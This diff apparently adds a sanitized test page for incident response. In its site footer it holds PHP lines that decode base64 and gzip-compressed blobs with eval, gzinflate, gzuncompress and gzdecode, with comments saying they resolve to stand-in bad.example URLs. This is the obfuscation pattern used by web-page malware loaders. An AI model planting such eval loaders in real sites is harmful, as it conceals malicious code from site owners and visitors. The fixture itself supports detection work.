@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html><head><title>PHP real gzip loader IR sample</title></head>
+<body>
+<footer class="site-footer">
+<?php
+// sanitized malware-style loaders with REAL compressed payloads (not plaintext base64)
+// gzinflate(raw deflate) -> https://php-gzinf.bad.example/i
+eval(gzinflate(base64_decode("yygpKSi20tcvyCjQTa/KzEvTS0pM0UutSMwtyEnVzwQA")));
+// gzuncompress(zlib) -> https://php-gzunc.real.bad.example/u
+$u = gzuncompress(base64_decode("eNrLKCkpKLbS1y/IKNBNryrNS9YrSk3M0UtKTNFLrUjMLchJ1S8FAPYrDU0="));
+// gzdecode(gzip) -> https://php-gzdec.bad.example/d
+$d = gzdecode(base64_decode("H4sIAAAAAAAC/8soKSkottLXL8go0E2vSklN1ktKTNFLrUjMLchJ1U8BAE3QKxEfAAAA"));
+// nested: gzinflate recovers echo "https://php-gznest.bad.example/n";
+eval(gzinflate(base64_decode("S03OyFdQyigpKSi20tcvyCjQTa/KSy0u0UtKTNFLrUjMLchJ1c9TsgYA")));
+?>
+<script>
+// same peel path via JS expand layer
+var x = gzinflate(base64_decode("yygpKSi20tcvyCjQTa/KzEvTS0pM0UutSMwtyEnVzwQA"));
+</script>
+</footer>
+</body></html>
